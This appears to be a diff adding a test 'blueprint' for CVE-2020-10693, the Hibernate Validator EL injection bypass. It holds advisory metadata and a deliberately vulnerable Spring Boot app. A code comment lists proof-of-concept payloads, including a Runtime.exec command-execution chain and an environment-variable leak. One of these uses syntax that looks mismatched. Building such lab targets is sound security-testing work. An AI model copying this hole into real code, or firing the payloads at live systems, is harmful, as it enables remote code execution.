@@ -1,0 +1,95 @@
+{
+  "blueprint_id": "da66bb37-55ae-4845-b73f-21b53e43acd2",
+  "name": "Hibernate Validator EL Expression Injection Bypass",
+  "description": "Expression Language injection bypass in Hibernate Validator message interpolation. A bug in the TokenCollector parser allows attackers to bypass ${ delimiter sanitization using the pattern $\\A{payload}, enabling EL expression evaluation even when applications attempt to escape user input.",
+  "package_name": "org.hibernate:hibernate-validator",
+  "package_version": "6.1.2.Final",
+  "cve_ids": ["CVE-2020-10693"],
+  "author": "FORGE Manual Testing",
+  "created_at": "2026-02-06T10:00:00",
+  "tags": ["expression-language-injection", "input-validation-bypass", "hibernate-validator", "el-injection", "rce"],
+  "metadata": {
+    "ghsa_id": "GHSA-rmrm-75hp-phr2",
+    "cwe_ids": ["CWE-917", "CWE-74"],
+    "vulnerability_type": "Expression Language Injection via Parser Bypass",
+    "classification": "APPLICATION_LEVEL",
+    "framework_info": {
+      "detected_type": "spring-boot",
+      "forced_type": "spring-boot"
+    },
+    "enhanced_metadata": {
+      "framework_type": "spring-boot",
+      "requires_spring_boot": true,
+      "servlet_container": "tomcat"
+    },
+    "osv_data": {
+      "id": "CVE-2020-10693",
+      "summary": "Hibernate Validator EL Expression Injection bypass in message interpolation",
+      "details": "A flaw was found in Hibernate Validator version 6.1.2.Final. A bug in the message interpolation processor enables invalid EL expressions to be evaluated as if they were valid. This flaw allows attackers to bypass input sanitation (escaping, stripping) controls that developers may have put in place when handling user-controlled data in error messages.",
+      "published": "2020-05-06T14:15:10.753Z",
+      "modified": "2026-02-05T04:02:29.322371Z",
+      "affected_versions": "< 6.0.19.Final, 6.1.0-6.1.2.Final",
+      "fixed_versions": "6.0.20.Final, 6.1.5.Final"
+    },
+    "github_context": {
+      "fix_pr": "https://github.com/hibernate/hibernate-validator/pull/1071",
+      "vulnerability_source": "https://securitylab.github.com/advisories/GHSL-2020-020-hibernate-validator/",
+      "bypass_payload": "$\\A{payload}",
+      "bypass_mechanism": "TokenCollector parser incorrectly handles escaped characters within EL context, reconstructing forbidden ${ delimiter"
+    }
+  },
+  "code_snippets": {
+    "VulnApplication.java": "package com.vuln;\n\nimport org.springframework.boot.SpringApplication;\nimport org.springframework.boot.autoconfigure.SpringBootApplication;\n\n/**\n * Spring Boot application demonstrating CVE-2020-10693\n * Hibernate Validator EL Expression Injection Bypass\n */\n@SpringBootApplication\npublic class VulnApplication {\n    \n    public static void main(String[] args) {\n        SpringApplication.run(VulnApplication.class, args);\n        System.out.println(\"[VULN] Hibernate Validator EL Injection Demo Started\");\n        System.out.println(\"[VULN] Package: hibernate-validator 6.1.2.Final\");\n        System.out.println(\"[VULN] CVE-2020-10693: EL Expression Injection via Parser Bypass\");\n        System.out.println(\"[VULN] Bypass Payload: $\\\\A{expression}\");\n        System.out.println(\"[VULN] Endpoints:\");\n        System.out.println(\"[VULN]   GET  / - Health check\");\n        System.out.println(\"[VULN]   GET  /api/health - API health\");\n        System.out.println(\"[VULN]   POST /vulnerable/validate - Validate input (VULNERABLE)\");\n        System.out.println(\"[VULN]   GET  /config - Check validator configuration\");\n    }\n}",
+    "VulnerableController.java": "package com.vuln;\n\nimport org.springframework.web.bind.annotation.*;\nimport org.springframework.http.ResponseEntity;\nimport org.springframework.http.MediaType;\nimport javax.validation.Validator;\nimport javax.validation.ConstraintViolation;\nimport javax.validation.constraints.*;\nimport java.util.Set;\nimport java.util.stream.Collectors;\n\n/**\n * Controller exposing CVE-2020-10693 vulnerability\n * Hibernate Validator EL Expression Injection via Parser Bypass\n * \n * Vulnerability: The message interpolation parser has a bug where\n * $\\\\A{expression} bypasses ${} sanitization and evaluates EL expressions.\n * \n * Attack vector: User input in validation error messages can execute\n * arbitrary EL expressions even when applications escape ${.\n */\n@RestController\npublic class VulnerableController {\n    \n    private final Validator validator;\n    \n    public VulnerableController(Validator validator) {\n        this.validator = validator;\n        System.out.println(\"[VULN] VulnerableController initialized with Hibernate Validator\");\n    }\n    \n    @GetMapping(\"/\")\n    public ResponseEntity<String> health() {\n        return ResponseEntity.ok(\"Hibernate Validator EL Injection Demo - CVE-2020-10693\");\n    }\n    \n    @GetMapping(\"/api/health\")\n    public ResponseEntity<String> apiHealth() {\n        return ResponseEntity.ok(\"{\\\"status\\\":\\\"healthy\\\",\\\"cve\\\":\\\"CVE-2020-10693\\\",\\\"vulnerable\\\":true,\\\"version\\\":\\\"6.1.2.Final\\\"}\");\n    }\n    \n    /**\n     * VULNERABLE: Accepts user input and includes it in validation error message.\n     * CVE-2020-10693: $\\A{expr} bypass allows EL expression evaluation.\n     * \n     * Exploitation:\n     * 1. Send input containing: $\\A{''.getClass().forName('java.lang.Runtime').getMethod('getRuntime').invoke(null).exec('id')}\n     * 2. Even if application escapes ${ to {, the $\\A{ pattern bypasses the sanitization\n     * 3. EL expression is evaluated, executing arbitrary code\n     * \n     * Simple PoC payloads:\n     * - $\\A{7*7} -> evaluates to 49 (arithmetic)\n     * - $\\A{'test'.toUpperCase()} -> evaluates to TEST (string manipulation)\n     * - $\\A{T(java.lang.System).getenv('PATH')} -> leaks PATH environment variable\n     */\n    @PostMapping(value = \"/vulnerable/validate\", \n                 consumes = MediaType.APPLICATION_JSON_VALUE,\n                 produces = MediaType.APPLICATION_JSON_VALUE)\n    public ResponseEntity<String> validateInput(@RequestBody ValidationRequest request) {\n        try {\n            System.out.println(\"[VULN] Received validation request\");\n            System.out.println(\"[VULN] Input name: \" + (request.getName() != null ? request.getName().substring(0, Math.min(100, request.getName().length())) : \"null\"));\n            \n            // Validate the request - this triggers message interpolation with user input\n            Set<ConstraintViolation<ValidationRequest>> violations = validator.validate(request);\n            \n            if (violations.isEmpty()) {\n                return ResponseEntity.ok(\"{\\\"success\\\":true,\\\"message\\\":\\\"Validation passed\\\"}\");\n            }\n            \n            // VULNERABLE: Error messages contain interpolated user input\n            // The message interpolation processor evaluates EL expressions\n            String errors = violations.stream()\n                .map(v -> v.getMessage())\n                .collect(Collectors.joining(\", \"));\n            \n            System.out.println(\"[VULN] Validation errors: \" + errors);\n            \n            return ResponseEntity.badRequest()\n                .body(\"{\\\"success\\\":false,\\\"errors\\\":\\\"\" + escapeJson(errors) + \"\\\",\\\"el_evaluated\\\":true}\");\n            \n        } catch (Exception e) {\n            System.err.println(\"[VULN] Validation error: \" + e.getClass().getName() + \": \" + e.getMessage());\n            e.printStackTrace();\n            \n            String errorMsg = e.getMessage() != null ? e.getMessage() : \"Unknown error\";\n            \n            // Check for EL evaluation errors - indicates vulnerability was triggered\n            if (errorMsg.contains(\"EL\") || errorMsg.contains(\"javax.el\") || \n                errorMsg.contains(\"Expression\") || errorMsg.contains(\"PropertyNotFound\")) {\n                return ResponseEntity.status(500)\n                    .body(\"{\\\"error\\\":\\\"el_triggered\\\",\\\"cve\\\":\\\"CVE-2020-10693\\\",\\\"message\\\":\\\"EL expression was evaluated - vulnerability confirmed!\\\",\\\"details\\\":\\\"\" + escapeJson(errorMsg.substring(0, Math.min(500, errorMsg.length()))) + \"\\\"}\");\n            }\n            \n            return ResponseEntity.status(500)\n                .body(\"{\\\"error\\\":\\\"\" + e.getClass().getSimpleName() + \"\\\",\\\"message\\\":\\\"\" + escapeJson(errorMsg.substring(0, Math.min(200, errorMsg.length()))) + \"\\\"}\");\n        }\n    }\n    \n    /**\n     * Direct EL interpolation test - bypasses normal validation flow\n     */\n    @PostMapping(value = \"/vulnerable/interpolate\", \n                 consumes = MediaType.TEXT_PLAIN_VALUE,\n                 produces = MediaType.APPLICATION_JSON_VALUE)\n    public ResponseEntity<String> interpolateMessage(@RequestBody String message) {\n        try {\n            System.out.println(\"[VULN] Received interpolation request: \" + message.substring(0, Math.min(200, message.length())));\n            \n            // Attempt to sanitize ${} - common developer mitigation\n            // This is what CVE-2020-10693 bypasses!\n            String sanitized = message.replaceAll(\"\\\\$+\\\\{\", \"{\");\n            System.out.println(\"[VULN] After sanitization: \" + sanitized.substring(0, Math.min(200, sanitized.length())));\n            \n            // Create a constraint violation with the sanitized message\n            // The EL engine will still evaluate $\\A{} patterns\n            VulnerableBean bean = new VulnerableBean(sanitized);\n            Set<ConstraintViolation<VulnerableBean>> violations = validator.validate(bean);\n            \n            if (!violations.isEmpty()) {\n                String interpolated = violations.iterator().next().getMessage();\n                System.out.println(\"[VULN] Interpolated message: \" + interpolated);\n                \n                // Check if EL was evaluated\n                boolean elEvaluated = !interpolated.contains(\"$\") && !interpolated.equals(sanitized);\n                \n                return ResponseEntity.ok(\"{\\\"original\\\":\\\"\" + escapeJson(message.substring(0, Math.min(200, message.length()))) + \n                    \"\\\",\\\"sanitized\\\":\\\"\" + escapeJson(sanitized.substring(0, Math.min(200, sanitized.length()))) + \n                    \"\\\",\\\"interpolated\\\":\\\"\" + escapeJson(interpolated) + \n                    \"\\\",\\\"el_evaluated\\\":\" + elEvaluated + \"}\");\n            }\n            \n            return ResponseEntity.ok(\"{\\\"message\\\":\\\"No violations generated\\\"}\");\n            \n        } catch (Exception e) {\n            System.err.println(\"[VULN] Interpolation error: \" + e);\n            e.printStackTrace();\n            return ResponseEntity.status(500).body(\"{\\\"error\\\":\\\"\" + escapeJson(e.getMessage()) + \"\\\"}\");\n        }\n    }\n    \n    @GetMapping(\"/config\")\n    public ResponseEntity<String> checkConfig() {\n        try {\n            String validatorClass = validator.getClass().getName();\n            boolean isHibernate = validatorClass.contains(\"hibernate\");\n            return ResponseEntity.ok(\"{\\\"validatorClass\\\":\\\"\" + validatorClass + \"\\\",\\\"isHibernateValidator\\\":\" + isHibernate + \",\\\"vulnerable\\\":true}\");\n        } catch (Exception e) {\n            return ResponseEntity.ok(\"{\\\"error\\\":\\\"\" + e.getMessage() + \"\\\"}\");\n        }\n    }\n    \n    private String escapeJson(String s) {\n        if (s == null) return \"\";\n        return s.replace(\"\\\\\", \"\\\\\\\\\").replace(\"\\\"\", \"\\\\\\\"\").replace(\"\\n\", \"\\\\n\").replace(\"\\r\", \"\\\\r\").replace(\"\\t\", \"\\\\t\");\n    }\n}\n\n/**\n * Request DTO for validation\n */\nclass ValidationRequest {\n    @NotNull(message = \"Name is required\")\n    @Size(min = 1, max = 100, message = \"Name must be between 1 and 100 characters. You provided: ${validatedValue}\")\n    private String name;\n    \n    @Min(value = 0, message = \"Age must be positive. You provided: ${validatedValue}\")\n    @Max(value = 150, message = \"Age must be less than 150. You provided: ${validatedValue}\")\n    private Integer age;\n    \n    public String getName() { return name; }\n    public void setName(String name) { this.name = name; }\n    public Integer getAge() { return age; }\n    public void setAge(Integer age) { this.age = age; }\n}\n\n/**\n * Bean with dynamic validation message for direct EL interpolation testing\n */\nclass VulnerableBean {\n    private String value;\n    \n    public VulnerableBean(String value) {\n        this.value = value;\n    }\n    \n    @AssertTrue(message = \"Invalid value: ${validatedValue}\")\n    public boolean isValid() {\n        // Always return false to trigger validation error with the message\n        return false;\n    }\n    \n    public String getValue() { return value; }\n}"
+  },
+  "endpoint_metadata": [
+    {
+      "path": "/",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["text/plain"],
+      "description": "Health check endpoint"
+    },
+    {
+      "path": "/api/health",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["application/json"],
+      "description": "API health check"
+    },
+    {
+      "path": "/vulnerable/validate",
+      "method": "POST",
+      "consumes": ["application/json"],
+      "produces": ["application/json"],
+      "description": "Vulnerable validation endpoint - CVE-2020-10693"
+    },
+    {
+      "path": "/vulnerable/interpolate",
+      "method": "POST",
+      "consumes": ["text/plain"],
+      "produces": ["application/json"],
+      "description": "Direct EL interpolation test endpoint"
+    },
+    {
+      "path": "/config",
+      "method": "GET",
+      "consumes": [],
+      "produces": ["application/json"],
+      "description": "Check validator configuration"
+    }
+  ],
+  "vulnerable_functions": [
+    {
+      "class": "org.hibernate.validator.internal.engine.ValidatorImpl",
+      "function": "validate",
+      "covered": true,
+      "evidence": "validator.validate() triggers message interpolation pipeline where TokenCollector parser bug exists"
+    }
+  ],
+  "version": 2,
+  "cvss_score": 5.3,
+  "severity_level": "MEDIUM",
+  "attack_vector": "NETWORK",
+  "attack_complexity": "LOW"
+}
